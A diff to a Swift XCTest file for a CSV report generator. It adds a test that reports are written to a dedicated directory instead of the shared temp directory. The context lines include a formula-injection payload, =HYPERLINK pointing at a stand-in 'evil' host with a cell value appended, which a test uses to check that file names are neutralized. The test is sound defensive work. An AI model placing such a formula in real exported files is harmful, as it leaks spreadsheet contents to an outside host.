@@ -26,6 +26,18 @@ final class ReportGeneratorTests: XCTestCase {
         return try String(contentsOf: url, encoding: .utf8)
     }
 
+    /// Reports go into their own directory, so hardening them never touches the
+    /// temp directory the rest of the app shares.
+    func testReportIsWrittenToTheDedicatedDirectory() throws {
+        let url = ReportGenerator.generateCSV(folderName: "Test", findingsByPath: [:])
+        defer { try? FileManager.default.removeItem(at: url) }
+        XCTAssertEqual(url.deletingLastPathComponent().standardizedFileURL,
+                       ReportGenerator.reportsDirectory().standardizedFileURL)
+        XCTAssertNotEqual(url.deletingLastPathComponent().standardizedFileURL,
+                          FileManager.default.temporaryDirectory.standardizedFileURL)
+        XCTAssertTrue(FileManager.default.fileExists(atPath: url.path))
+    }
+
     func testCSVNeutralizesFormulaInjectionInFileName() throws {
         let payload = "=HYPERLINK(\"http://evil/?x\"&A1,\"open\")"
         let csv = try csvContents(fileName: payload)
